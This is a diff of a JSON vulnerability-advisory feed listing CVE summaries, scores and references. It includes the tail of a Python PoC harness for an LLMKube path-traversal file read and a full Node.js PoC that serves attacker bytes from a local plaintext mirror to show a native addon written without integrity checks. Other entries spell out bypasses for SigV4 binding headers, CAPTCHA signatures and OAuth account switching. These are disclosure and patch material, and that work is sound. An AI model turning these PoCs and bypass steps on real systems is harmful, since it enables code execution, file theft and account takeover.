 try:\n        build_image()\n        output, returncode = run_poc(args.target)\n        ev = parse_evidence(output, args.target)\n\n        if returncode == 0 and ev[\"step3_open_success\"] and ev[\"bytes_read\"]:\n            passed = True\n            verdict = \"PASS\"\n            exfil_preview = \"\\n\".join(ev[\"exfiltrated_lines\"][:5]) or \"(binary data)\"\n            reason = (\n                f\"LLMKube copyLocalModel()이 Model.spec.source={args.target!r} 값을 \"\n                f\"경로 허용목록 검사 없이 os.Open()에 전달함. \"\n                f\"isLocalSource()와 getLocalPath() 실함수 호출로 재현됨. \"\n                f\"컨테이너 내 {ev['bytes_read']}바이트 파일 읽기 성공.\"\n            )\n            evidence = (\n                f\"os.Open({args.target!r}) 성공 — {ev['bytes_read']}바이트 읽음.\\n\"\n                f\"파일 내용 앞 5행:\\n{exfil_preview}\"\n            )\n        else:\n            reason = (\n                f\"PoC 컨테이너 종료 코드 {returncode}. \"\n                f\"os.Open 성공 여부: {ev['step3_open_success']}, \"\n                f\"읽은 바이트: {ev['bytes_read']}. \"\n                f\"실행 로그를 확인하여 오류 원인 파악 필요.\"\n            )\n            evidence = output[:1000]\n\n    except Exception as exc:\n        reason = f\"재현 실패 — 예외 발생: {exc}\"\n        evidence = str(exc)\n        print(f\"\\n[!] ERROR: {exc}\", file=sys.stderr)\n\n    finally:\n        if not args.keep:\n            remove_image()\n\n    result = {\n        \"passed\": passed,\n        \"verdict\": verdict,\n        \"reason\": reason,\n        \"build_command\": build_command,\n        \"run_command\": run_command,\n        \"poc_command\": poc_command,\n        \"evidence\": evidence,\n        \"artifacts\": [\"Dockerfile\", \"poc.py\", \"exploit/main.go\", \"exploit/go.mod\"],\n    }\n\n    print(\"\\n=== [RESULT] ===\")\n    print(json.dumps(result, ensure_ascii=False, indent=2))\n\n    with open(args.output, \"w\", encoding=\"utf-8\") as fh:\n        json.dump(result, fh, ensure_ascii=False, indent=2)\n    print(f\"\\n[+] Result written to: {args.output}\")\n\n    sys.exit(0 if passed else 1)\n\nif __name__ == \"__main__\":\n    main()\n```",
-      "cvssScore": 7.7,
-      "severity": "High",
-      "published": "2026-11-18",
-      "modified": "2026-11-18",
-      "cwe": {
-        "cwe_id": "CWE-22",
-        "name": "Improper Limitation of a Pathname to a Restricted Directory"
-      },
-      "references": [
-        "https://github.com/defilantech/LLMKube/security/advisories/GHSA-jw3m-8q7m-f35r",
-        "https://github.com/defilantech/LLMKube/pull/981",
-        "https://github.com/defilantech/LLMKube/commit/ec2647fd4557962a971a1bc9435790b8e77ce961",
-        "https://github.com/defilantech/LLMKube/releases/tag/v0.9.0",
-        "https://github.com/advisories/GHSA-jw3m-8q7m-f35r"
-      ],
-      "vulnerableProducts": [
-        "github.com/defilantech/llmkube go"
-      ],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2026-73864",
-      "summary": "## Description\n\n`bin/install-from-cache.js` downloads a prebuilt native addon (`*.node`) over the network and writes it directly to the artifact path **with no cryptographic integrity verification of any kind** — no checksum manifest, no signature, no SRI. A scan of the whole package for `createHash|sha256|checksum|integrity|digest|signature` finds nothing. The file is then `require()`-loaded by the consumer, which executes the addon's native module-init code. Anyone able to influence the download achieves code execution on the installing machine.\n\n### Affected code (v1.6.0)\n\n- **Mirror is fully attacker-steerable via an env var, no host pinning** — `bin/install-from-cache.js:80`:\n  ```js\n  let assetUrl = mirrorHost || process.env[mirrorEnvVar] || 'https://github.com';\n  ```\n  `re2` passes `--host-var RE2_DOWNLOAD_MIRROR`, so setting `RE2_DOWNLOAD_MIRROR` (CI config, `.npmrc`/env passthrough, a compromised CI job, a poisoned shell profile) redirects 100% of the download to an arbitrary host with zero pinning.\n\n- **The write sink is a bare `writeFile`, no verification** — `bin/install-from-cache.js:185-187`:\n  ```js\n  const write = async (name, data) => {\n    await fsp.mkdir(path.dirname(name), {recursive: true});\n    await fsp.writeFile(name, data);   // `data` is the raw HTTP response body\n  };\n  ```\n\n- **Cleartext transfer + silent protocol downgrade on redirect** — `bin/install-from-cache.js:155,165`:\n  ```js\n  const httpLib = isHttps.test(url) ? https : isHttp.test(url) ? http : null;   // http:// supported\n  ...\n  get(res.headers.location).then(resolve, reject);   // re-derives protocol from the NEW url\n  ```\n  An `https://` asset that 302-redirects to `http://` is followed and fetched over plaintext, no warning, no scheme pinning, no redirect cap.\n\n### The post-download \"verification\" is not an integrity gate\n\n`isVerified()` optionally runs `npm run verify-build` / `npm test` *after* writing the file. For `re2`, `scripts/verify-build.js` `require()`s the binary as its first line — i.e. the downloaded addon's native code has **already executed** by the time any check runs. It is a functional smoke test, not an integrity gate, and it is skipped entirely when any `npm_config_platform*` env var is set (`:120-122`).\n\n## Proof of concept\n\nA self-contained, **non-malicious** PoC (`poc.js`) proves the missing-integrity property against the real `install-from-cache`, without shipping a weaponized binary: it stands up a plaintext-HTTP \"mirror\" serving a sentinel payload, runs `install-from-cache` with `RE2_DOWNLOAD_MIRROR` pointed at it, and shows the served bytes are written **verbatim** to `build/Release/re2.node`:\n\n```\nnpm i install-artifact-from-github\nIAFG_BIN=./node_modules/install-artifact-from-github/bin/install-from-cache.js node poc.js\n```\n```\nattacker mirror (plaintext http) on 127.0.0.1:PORT\n  [mirror] served 2083 attacker bytes over HTTP for /uhop/node-re2/releases/download/1.24.1/darwin-arm64-137\nWriting to build/Release/re2.node ... Done.\ninstall-from-cache exit: 0\nserved   sha256: ec6fdde6...4ebc\nwritten  sha256: ec6fdde6...4ebc\n✓ attacker bytes written VERBATIM to build/Release/re2.node — NO integrity check rejected them\n```\n\nThe install **succeeds (exit 0)** with attacker-controlled bytes at the artifact path. Because a real `.node` executes on `require()` (NAPI/`NODE_MODULE` init), substituting a malicious one yields code execution in the installing/running process. (A full code-execution harness using a benign marker-writing native addon was verified separately and is available on request; withheld here to avoid shipping executable payloads.)\n\n## Attack scenarios (any one suffices)\n- Attacker-configured or later-compromised `RE2_DOWNLOAD_MIRROR`.\n- Tampered GitHub release / compromised maintainer account — no checksum detects a swapped asset, even over HTTPS.\n- On-path attacker where a plaintext (`http://`) mirror or an `https→http` redirect is in play.\n\n## Suggested fix\n1. Publish per-release `SHASUMS256.txt` (or embed expected digests) and verify the download's SHA-256 **before** writing/loading; refuse on mismatch. (This is the model `prebuild-install` already uses.)\n2. Reject `http://` asset URLs and `https→http` redirect downgrades; pin scheme across redirects; cap redirect count/hosts.\n3. Document that `verify-build`/`test` run *after* load and cannot gate integrity.\n\n## PoC\n**poc.js:**\n\n```js\n// PoC — install-artifact-from-github writes a network-downloaded artifact to disk with NO\n// integrity verification, from an env-controlled mirror, over plaintext HTTP.\n//\n// This proves the CORE defect (arbitrary attacker-supplied bytes become build/Release/re2.node\n// with zero checksum/signature check) WITHOUT shipping a weaponized native binary: we serve a\n// sentinel payload and show byte-for-byte (sha256) that it is written verbatim as the artifact.\n// Because a .node artifact is dlopen()'d on require (running its module-init native code), an\n// attacker who substitutes it — via a compromised/attacker-set RE2_DOWNLOAD_MIRROR, a tampered\n// GitHub release, or an on-path MITM on the plaintext path — achieves code execution.\n//\n// Run:  IAFG_BIN=/path/to/install-artifact-from-github/bin/install-from-cache.js node poc.js\n//       (defaults to require.resolve if install-artifact-from-github is installed nearby)\nconst http = require('http');\nconst fs = require('fs');\nconst os = require('os');\nconst path = require('path');\nconst crypto = require('crypto');\nconst { spawn } = require('child_process');\n\nconst IAFG = process.env.IAFG_BIN || require.resolve('install-artifact-from-github/bin/install-from-cache.js');\nconst SENTINEL = Buffer.from('ATTACKER-CONTROLLED-ARTIFACT-BYTES-' + 'A'.repeat(2048)); // stand-in for a malicious .node\nconst servedSha = crypto.createHash('sha256').update(SENTINEL).digest('hex');\n\nconst work = fs.mkdtempSync(path.join(os.tmpdir(), 'iafg-poc-'));\nfs.writeFileSync(path.join(work, 'package.json'), JSON.stringify({\n  name: 're2', version: '1.24.1', repository: { type: 'git', url: 'https://github.com/uhop/node-re2.git' },\n  scripts: { 'verify-build': 'node -e \"process.exit(0)\"' } // trivial pass; the WRITE happened before this\n}));\n\nconst server = http.createServer((req, res) => {\n  process.stdout.write(`  [mirror] served ${SENTINEL.length} attacker bytes over HTTP for ${req.url}\\n`);\n  res.writeHead(200, { 'content-type': 'application/octet-stream' });\n  res.end(SENTINEL);\n});\n\nserver.listen(0, '127.0.0.1', () => {\n  const port = server.address().port;\n  console.log(`attacker mirror (plaintext http) on 127.0.0.1:${port}`);\n  const child = spawn('node', [IAFG,\n    '--artifact', 'build/Release/re2.node',\n    '--host-var', 'RE2_DOWNLOAD_MIRROR',\n    '--skip-path-var', 'RE2_DOWNLOAD_SKIP_PATH',\n    '--skip-ver-var', 'RE2_DOWNLOAD_SKIP_VER'], {\n    cwd: work, stdio: ['ignore', 'inherit', 'ignore'],\n    env: { ...process.env, RE2_DOWNLOAD_MIRROR: `http://127.0.0.1:${port}`,\n      npm_package_version: '1.24.1', npm_package_github: 'https://github.com/uhop/node-re2',\n      npm_package_scripts_verify_build: 'node -e \"process.exit(0)\"' }\n  });\n  child.on('exit', (code) => {\n    server.close();\n    console.log('install-from-cache exit:', code);\n    const artifact = path.join(work, 'build/Release/re2.node');\n    if (fs.existsSync(artifact)) {\n      const writtenSha = crypto.createHash('sha256').update(fs.readFileSync(artifact)).digest('hex');\n      console.log('served   sha256:', servedSha);\n      console.log('written  sha256:', writtenSha);\n      console.log(servedSha === writtenSha\n        ? '✓ attacker bytes written VERBATIM to build/Release/re2.node — NO integrity check rejected them (served over plaintext HTTP from an env-controlled mirror). A real .node here would execute on require().'\n        : '✗ sha mismatch');\n    } else {\n      console.log('✗ artifact not written (check IAFG_BIN path)');\n    }\n    fs.rmSync(work, { recursive: true, force: true });\n  });\n});\n```\n\n## Patches\n\nFixed in **1.7.0** via hash-bag verification. The consuming package publishes an `artifactHashes` map (`slot → sha256:<hex>` of the decompressed binary) in its *own* `package.json` — immutable once on npm, stamped at publish time by the new `hash-github-cache --write` bin (e.g. wired as `prepublishOnly`). `install-from-cache` now verifies the decompressed download **before writing it to disk**; a hash mismatch or a missing slot rejects the download and falls back to building from source. Verification is scoped to the default `github.com` source — an explicitly configured mirror (`--host` / mirror env var) remains trust-the-mirror by design. Because the bytes are checked against the published bag, an on-path attacker or an `https→http` transport downgrade on the default path is also defeated by content verification.\n\nNote: verification activates only when the consuming package ships an `artifactHashes` bag; packages without one behave as before (backward-compatible, zero-config default). `node-re2 >= 1.26.0` publishes a stamped bag.\n\n## Workarounds\n\nOn `<= 1.6.0`: skip downloading entirely and build from source via the documented dev short-circuit (`DEVELOPMENT_SKIP_GETTING_ASSET` env var, or a `.development` file). 1.7.0 adds first-class `--force-build` / `DOWNLOAD_FORCE_BUILD` for the same effect. In all versions, never point a mirror variable (e.g. `RE2_DOWNLOAD_MIRROR`) at a host you do not fully control.",
-      "cvssScore": 7.5,
-      "severity": "High",
-      "published": "2026-11-18",
-      "modified": "2026-11-18",
-      "cwe": {
-        "cwe_id": "CWE-494",
-        "name": "Download of Code Without Integrity Check"
-      },
-      "references": [
-        "https://github.com/uhop/install-artifact-from-github/security/advisories/GHSA-88q3-gch3-5396",
-        "https://github.com/uhop/install-artifact-from-github/commit/1d2d8637556a03f6235e50fe0c238c6dce291633",
-        "https://github.com/uhop/install-artifact-from-github/releases/tag/1.7.0",
-        "https://github.com/advisories/GHSA-88q3-gch3-5396"
-      ],
-      "vulnerableProducts": [
-        "install-artifact-from-github npm"
-      ],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2026-71861",
-      "summary": "### Summary\n\nThe `auth/aws` package of the `chainguard.dev/sdk` Go library provides Chainguard's AWS-backed identity federation (an AWS workload proves its identity to Chainguard by signing an AWS STS `GetCallerIdentity` request). Its verifier, `VerifyToken`, reads the `Chainguard-Audience` and `Chainguard-Identity` binding headers from a presented token but does not require them to be covered by the SigV4 signature. AWS STS validates only the headers listed in `SignedHeaders` and ignores all others, so an attacker can take a `GetCallerIdentity` request that a victim signed for a *different* relying party, inject or rewrite those two headers *after* signing (without invalidating the signature), and replay it to any service that authenticates callers with `VerifyToken`. The binding those headers were meant to provide is therefore forgeable — a verifier-side (relying-party) authentication bypass / cross-service token replay.\n\n### Background\n\nThe package uses the standard \"signed `GetCallerIdentity`\" pattern — the same approach HashiCorp Vault's AWS auth method and Kubernetes `aws-iam-authenticator` use: the caller signs an AWS STS `GetCallerIdentity` request with its AWS credentials to prove who it is, and presents that signed request as a bearer token. It has two halves:\n\n- `GenerateToken` (client): builds the `GetCallerIdentity` request, adds the `Chainguard-Audience` and `Chainguard-Identity` headers that bind the proof to a specific Chainguard audience (issuer) and assumable identity, SigV4-signs it, and serializes it into a token.\n- `VerifyToken` (relying party): decodes the token, checks those two binding headers, forwards the request to AWS STS to confirm the caller's real AWS identity (ARN), and returns it so a Chainguard token can be issued for that identity.\n\nThe binding headers exist so a proof minted for one audience/identity cannot be reused for another — a defense against cross-service replay — and their security depends entirely on being covered by the SigV4 signature.\n\n### Impact\n\nA relying party calling `auth/aws.VerifyToken` can be induced to accept a `GetCallerIdentity` proof that a victim produced for an unrelated purpose — for example a request minted for HashiCorp Vault's AWS auth method, Kubernetes `aws-iam-authenticator`, a different audience, or one captured from logs or a proxy — and to treat it as proof of the victim's AWS identity for an attacker-chosen audience and identity. The signed request is valid within its ~15-minute window. No access to the victim's AWS credentials is required; the attacker only needs a fresh signed `GetCallerIdentity` request from the victim principal.\n\nCode that uses only `auth/aws.GenerateToken` (token generation) is not affected — the generator correctly includes the binding headers in the signature. Only verifiers using `auth/aws.VerifyToken` are affected.\n\n### Affected versions\n\nAll released versions of `chainguard.dev/sdk` that include `auth/aws.VerifyToken`, up to and including `v0.1.106`.\n\n### Patches\n\nFixed in `chainguard.dev/sdk` [v0.1.107](https://github.com/chainguard-dev/sdk/releases/tag/v0.1.107). The fix requires both the `Chainguard-Audience` and `Chainguard-Identity` headers to be present in the request's SigV4 `SignedHeaders` before their values are trusted (mirroring the mitigation HashiCorp Vault applies by requiring `X-Vault-AWS-IAM-Server-ID` to be signed). It additionally adds defense-in-depth checks on the request method, the STS host, and the request timestamp. Upgrade to v0.1.107 or later.\n\n### Workarounds\n\nThere is no client-side workaround; the fix is in the verifier. Operators of services that verify AWS-backed identities with `VerifyToken` should upgrade as soon as the patched release is available.\n\n### References\n\n- AWS Signature Version 4 — signed headers: https://docs.aws.amazon.com/IAM/latest/UserGuide/reference_sigv.html\n- Comparable mitigation: HashiCorp Vault requires the `X-Vault-AWS-IAM-Server-ID` header to appear in `SignedHeaders` before trusting it.\n\n### Credits\n\nReported by Kris Kennaway (Datadog).",
-      "cvssScore": 7.4,
-      "severity": "High",
-      "published": "2026-11-18",
-      "modified": "2026-11-18",
-      "cwe": {
-        "cwe_id": "CWE-290",
-        "name": "Authentication Bypass by Spoofing"
-      },
-      "references": [
-        "https://github.com/chainguard-dev/sdk/security/advisories/GHSA-wq26-3j2m-4hvv",
-        "https://nvd.nist.gov/vuln/detail/CVE-2026-71861",
-        "https://github.com/chainguard-dev/sdk/commit/d27997d62aaffe85f905cce4cbe8cdebbd5e24eb",
-        "https://github.com/chainguard-dev/sdk/releases/tag/v0.1.107",
-        "https://github.com/advisories/GHSA-wq26-3j2m-4hvv"
-      ],
-      "vulnerableProducts": [
-        "chainguard.dev/sdk go"
-      ],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2026-71481",
-      "summary": "In altcha-org/altcha v2, the verifySolution method skips HMAC signature verification when the signature field is absent from the challenge payload, even when hmacSignatureSecret is configured.\n\nAn attacker who strips the signature key from the challenge JSON passes the condition as false, bypassing tamper-detection entirely. The PoW solution check then runs against unverified parameters — allowing an attacker to self-issue a low-difficulty challenge, solve it trivially, and submit a payload that verifies as true.\n\nImpact:\nComplete CAPTCHA bypass on any deployment that sets hmacSignatureSecret (the recommended production configuration).\n\nFix:\nThe check was split so that a missing signature is explicitly rejected when a secret is configured.",
-      "cvssScore": 7.5,
-      "severity": "High",
-      "published": "2026-11-18",
-      "modified": "2026-11-18",
-      "cwe": {
-        "cwe_id": "CWE-347",
-        "name": "Improper Verification of Cryptographic Signature"
-      },
-      "references": [
-        "https://github.com/altcha-org/altcha-lib-php/security/advisories/GHSA-82w8-65qw-gch6",
-        "https://github.com/altcha-org/altcha-lib-php/commit/8b02ad2c9b82998613bac4d093517d457061cbbe",
-        "https://github.com/altcha-org/altcha-lib-php/releases/tag/v2.0.3",
-        "https://github.com/advisories/GHSA-82w8-65qw-gch6"
-      ],
-      "vulnerableProducts": [
-        "altcha-org/altcha composer"
-      ],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2026-71425",
-      "summary": "### Impact\nOutstatic’s authenticated GitHub REST proxy accepted an unvalidated endpoint parameter and constructed an upstream GitHub API URL by string concatenation while attaching the authenticated user’s GitHub OAuth token.\n\nA user with access to the Outstatic dashboard could craft a request that caused the server to send their own GitHub OAuth token to a non-GitHub host. If that token was captured, it could be used to access GitHub resources available to that same user, including private repositories depending on granted scopes.\n\nThis does not allow unauthenticated attackers to access private repository data, and it does not directly expose another user’s GitHub token without an additional same-origin execution or request-forging primitive.\n\n### Patches\nThe issue has been patched by validating that proxied requests resolve to the exact https://api.github.com/ origin and by restricting forwarded request headers.\n\nUsers should upgrade to v2.2.1 or later.\n\n### Workarounds\nIf upgrading immediately is not possible, restrict access to /api/outstatic/github to trusted dashboard users only, or temporarily disable the endpoint if it is not needed.\n\nAs a temporary code-level mitigation, reject body-provided endpoint values that do not begin with /, verify the parsed URL origin is exactly https://api.github.com/, and block forwarding of sensitive headers such as Authorization, Host, and User-Agent.\n\nUsers who suspect their token was exposed should revoke the affected GitHub OAuth authorization and sign in again.",
-      "cvssScore": 6.5,
-      "severity": "Medium",
-      "published": "2026-11-18",
-      "modified": "2026-11-18",
-      "cwe": {
-        "cwe_id": "CWE-918",
-        "name": "Server-Side Request Forgery"
-      },
-      "references": [
-        "https://github.com/avitorio/outstatic/security/advisories/GHSA-7jvc-9xq8-frff",
-        "https://github.com/avitorio/outstatic/commit/03b9147a04336986174ef0be1c300b3abbbec3e1",
-        "https://github.com/avitorio/outstatic/releases/tag/v2.2.1",
-        "https://github.com/advisories/GHSA-7jvc-9xq8-frff"
-      ],
-      "vulnerableProducts": [
-        "outstatic npm"
-      ],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2026-101132",
-      "summary": "A security flaw has been discovered in DeepSeek deepseek-harness up to 0.1.7-rc.2. The affected element is the function loadProfile of the file packages/boot/app-boot/src/profile.ts of the component Bundle Patch Handler. The manipulation of the argument dsh.bundle.patch results in path traversal. The attack may be performed from remote. The attack requires a high level of complexity. The exploitability is described as difficult. The exploit has been released to the public and may be used for attacks. The vendor was contacted early about this disclosure but did not respond in any way.",
-      "cvssScore": 5.2,
-      "severity": "Medium",
-      "published": "2026-09-28",
-      "modified": "2026-09-28",
-      "cwe": null,
-      "references": [
-        "https://nvd.nist.gov/vuln/detail/CVE-2026-101132",
-        "https://github.com/deepseek-ai/deepseek-harness/discussions/3354",
-        "https://vuldb.com/cve/CVE-2026-101132",
-        "https://vuldb.com/submit/938664",
-        "https://vuldb.com/vuln/410989"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2026-102010",
-      "summary": "A flaw was found in GCC. When an application calls the erase_if function on a binary heap priority queue in libstdc++, the library reallocates storage but fails to update its internal entry pointer. An attacker capable of triggering this operation can exploit this use-after-free condition, leading to a Denial of Service (DoS) via an application crash or potential memory corruption.",
-      "cvssScore": 7.4,
-      "severity": "High",
-      "published": "2026-09-28",
-      "modified": "2026-10-02",
-      "cwe": null,
-      "references": [
-        "https://nvd.nist.gov/vuln/detail/CVE-2026-102010",
-        "https://access.redhat.com/errata/RHSA-2026:73642",
-        "https://access.redhat.com/errata/RHSA-2026:74569",
-        "https://access.redhat.com/security/cve/CVE-2026-102010",
-        "https://bugzilla.redhat.com/show_bug.cgi?id=2478395"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2026-84894",
-      "summary": "In moxygen before commit 004123dd24c3, MoQSession::dataStreamReadLoop keeps using a stream read handle after reading a FIN, which invalidates the handle under proxygen's WebTransport API. A remote peer can trigger the stale use by opening a data stream that names an unknown track alias and carries the FIN in the same write.",
-      "cvssScore": null,
-      "severity": "Unknown",
-      "published": "2026-09-28",
-      "modified": "2026-09-28",
-      "cwe": null,
-      "references": [
-        "https://nvd.nist.gov/vuln/detail/CVE-2026-84894",
-        "https://github.com/facebookexperimental/moxygen/commit/004123dd24c30dad6b649163575145f240dabc94",
-        "https://www.facebook.com/security/advisories/cve-2026-84894"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2026-97686",
-      "summary": "Wind River VxWorks 7 prior to 26.09, specific system call arguments can result in the IPNET subsystem failing to properly release allocated kernel memory and system file descriptors before terminating the calling application. Fixed in Version 26.09. \n\nSecurity Researcher: Zhi Yang Bingren Wu Finding",
-      "cvssScore": 6.1,
-      "severity": "Medium",
-      "published": "2026-09-28",
-      "modified": "2026-09-28",
-      "cwe": null,
-      "references": [
-        "https://nvd.nist.gov/vuln/detail/CVE-2026-97686",
-        "https://support2.windriver.com/index.php?page=cve&order_by=cve_modified_date&order_way=asc#list"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2000-0484",
-      "summary": "Small HTTP Server ver 3.06 contains a memory corruption bug causing a memory overflow. The overflowed buffer crashes into a Structured Exception Handler resulting in a Denial of Service.",
-      "cvssScore": 5,
-      "severity": "Medium",
-      "published": "2000-06-15",
-      "modified": null,
-      "cwe": null,
-      "references": [
-        "http://marc.info/?l=bugtraq&m=96113651713414&w=2",
-        "http://marc.info/?l=ntbugtraq&m=96151775004229&w=2",
-        "http://www.securityfocus.com/bid/1355",
-        "https://exchange.xforce.ibmcloud.com/vulnerabilities/4692",
-        "https://gist.github.com/0xHop/66609ec1e243b913361e1acfa5253806"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2000-1092",
-      "summary": "loadpage.cgi CGI program in EZshopper 3.0 and 2.0 allows remote attackers to list and read files in the EZshopper data directory by inserting a \"/\" in front of the target filename in the \"file\" parameter.",
-      "cvssScore": 5,
-      "severity": "Medium",
-      "published": "2001-01-09",
-      "modified": null,
-      "cwe": null,
-      "references": [
-        "http://marc.info/?l=bugtraq&m=97676270729984&w=2",
-        "http://www.securityfocus.com/bid/2109",
-        "https://exchange.xforce.ibmcloud.com/vulnerabilities/5740",
-        "http://marc.info/?l=bugtraq&m=97676270729984&w=2",
-        "http://www.securityfocus.com/bid/2109"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2002-0115",
-      "summary": "Snort 1.8.3 does not properly define the minimum ICMP header size, which allows remote attackers to cause a denial of service (crash and core dump) via a malformed ICMP packet.",
-      "cvssScore": 5,
-      "severity": "Medium",
-      "published": "2002-03-25",
-      "modified": null,
-      "cwe": null,
-      "references": [
-        "http://online.securityfocus.com/archive/1/249340",
-        "http://online.securityfocus.com/cgi-bin/archive.pl?id=1&start=2002-03-08&end=2002-03-14&mid=249623&threads=1",
-        "http://www.iss.net/security_center/static/7874.php",
-        "http://www.osvdb.org/2022",
-        "http://www.securityfocus.com/bid/3849"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2002-0069",
-      "summary": "Memory leak in SNMP in Squid 2.4 STABLE3 and earlier allows remote attackers to cause a denial of service.",
+      "id": "CVE-2026-82851",
+      "summary": "The Masteriyo LMS  WordPress plugin before 3.4.1 does not verify ownership of, or restrict the type of, the records a user requests for download, allowing users with the instructor role to retrieve the full content and metadata of arbitrary posts, including other instructors' private and draft courses.",
       "cvssScore": 2.6,
       "severity": "Low",
-      "published": "2002-03-08",
-      "modified": null,
+      "published": "2026-09-12",
+      "modified": "2026-09-12",
       "cwe": null,
       "references": [
-        "ftp://ftp.freebsd.org/pub/FreeBSD/CERT/advisories/FreeBSD-SA-02:12.squid.asc",
-        "http://archives.neohapsis.com/archives/linux/caldera/2002-q1/0014.html",
-        "http://distro.conectiva.com.br/atualizacoes/?id=a&anuncio=000464",
-        "http://marc.info/?l=bugtraq&m=101431040422095&w=2",
-        "http://marc.info/?l=bugtraq&m=101443252627021&w=2"
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-82851",
+        "https://wpscan.com/vulnerability/07664081-72c3-4f7e-9324-e0047b6e6d22"
       ],
       "vulnerableProducts": [],
       "isExploited": false
     },
     {
-      "id": "CVE-2002-0081",
-      "summary": "Buffer overflows in (1) php_mime_split in PHP 4.1.0, 4.1.1, and 4.0.6 and earlier, and (2) php3_mime_split in PHP 3.0.x allows remote attackers to execute arbitrary code via a multipart/form-data HTTP POST request when file_uploads is enabled.",
-      "cvssScore": 7.5,
-      "severity": "High",
-      "published": "2002-03-08",
-      "modified": null,
-      "cwe": null,
-      "references": [
-        "http://distro.conectiva.com.br/atualizacoes/?id=a&anuncio=000468",
-        "http://marc.info/?l=bugtraq&m=101484705523351&w=2",
-        "http://marc.info/?l=bugtraq&m=101497256024338&w=2",
-        "http://marc.info/?l=bugtraq&m=101537076619812&w=2",
-        "http://marc.info/?l=ntbugtraq&m=101484975231922&w=2"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2001-1180",
-      "summary": "FreeBSD 4.3 does not properly clear shared signal handlers when executing a process, which allows local users to gain privileges by calling rfork with a shared signal handler, having the child process execute a setuid program, and sending a signal to the child.",
-      "cvssScore": 7.2,
-      "severity": "High",
-      "published": "2001-07-10",
-      "modified": null,
-      "cwe": null,
-      "references": [
-        "ftp://ftp.freebsd.org/pub/FreeBSD/CERT/advisories/FreeBSD-SA-01:42.signal.v1.1.asc",
-        "http://archives.neohapsis.com/archives/bugtraq/2001-07/0179.html",
-        "http://ciac.llnl.gov/ciac/bulletins/l-111.shtml",
-        "http://www.kb.cert.org/vuls/id/943633",
-        "http://www.osvdb.org/1897"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2001-1322",
-      "summary": "xinetd 2.1.8 and earlier runs with a default umask of 0, which could allow local users to read or modify files that are created by an application that runs under xinetd but does not set its own safe umask.",
-      "cvssScore": 3.6,
-      "severity": "Low",
-      "published": "2001-07-10",
-      "modified": null,
-      "cwe": null,
-      "references": [
-        "http://distro.conectiva.com.br/atualizacoes/?id=a&anuncio=000404",
-        "http://download.immunix.org/ImmunixOS/7.0/updates/IMNX-2001-70-024-01",
-        "http://www.debian.org/security/2001/dsa-063",
-        "http://www.iss.net/security_center/static/6657.php",
-        "http://www.linux-mandrake.com/en/security/2001/MDKSA-2001-055.php3"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2001-1038",
-      "summary": "Cisco SN 5420 Storage Router 1.1(3) and earlier allows remote attackers to cause a denial of service (reboot) via a series of connections to TCP port 8023.",
-      "cvssScore": 5,
-      "severity": "Medium",
-      "published": "2001-07-11",
-      "modified": null,
-      "cwe": null,
-      "references": [
-        "http://www.ciac.org/ciac/bulletins/l-112.shtml",
-        "http://www.cisco.com/warp/public/707/SN-kernel-pub.html",
-        "http://www.osvdb.org/1899",
-        "http://www.securityfocus.com/bid/3014",
-        "https://exchange.xforce.ibmcloud.com/vulnerabilities/6826"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2026-100108",
-      "summary": "The Social Share Buttons plugin for WordPress is vulnerable to Stored Cross-Site Scripting via the 'form (containing share_url)' parameter in all versions up to, and including, 1.30 due to insufficient input sanitization and output escaping. This makes it possible for authenticated attackers, with subscriber-level access and above, to inject arbitrary web scripts in pages that will execute whenever a user accesses an injected page. Exploitation requires that the 7-day review-nag timer has elapsed since the attacker's first wp-admin visit, as the nonce needed to reach the save-network handler is only rendered in the DOM once that timer has passed.",
-      "cvssScore": 4.6,
-      "severity": "Medium",
-      "published": "2026-10-16",
-      "modified": "2026-10-16",
-      "cwe": null,
-      "references": [
-        "https://nvd.nist.gov/vuln/detail/CVE-2026-100108",
-        "https://plugins.trac.wordpress.org/browser/share-button/tags/1.30/admin/review_notice.php#L26",
-        "https://plugins.trac.wordpress.org/browser/share-button/tags/1.30/classes/blocks/network-block.php#L47",
-        "https://plugins.trac.wordpress.org/browser/share-button/tags/1.30/classes/class-network.php#L275",
-        "https://plugins.trac.wordpress.org/browser/share-button/tags/1.30/classes/class-social-networks.php#L370"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2026-19076",
-      "summary": "Mattermost versions 11.10.x <= 11.10.0, 11.7.x <= 11.7.9, 11.9.x <= 11.9.1, 11.8.x <= 11.8.5 fail to reject OAuth application sessions in the account type switch endpoint, which allows an attacker with a valid OAuth bearer token for a target user to permanently take over that user's SSO-backed account by setting an attacker-controlled password and detaching the account from its identity provider via a crafted request to POST /api/v4/users/login/switch.. Mattermost Advisory ID: MMSA-2026-00758",
-      "cvssScore": 4.4,
-      "severity": "Medium",
-      "published": "2026-10-16",
-      "modified": null,
-      "cwe": "CWE-863",
-      "references": [
-        "https://mattermost.com/security-updates"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2026-114173",
-      "summary": "The Ortto plugin for WordPress before 1.0.25 did not filter the WooCommerce product data it embedded in public storefront pages. An unauthenticated threat actor could read product passwords and private product metadata from an affected store.",
-      "cvssScore": 5.3,
-      "severity": "Medium",
-      "published": "2026-10-29",
-      "modified": "2026-10-29",
-      "cwe": null,
-      "references": [
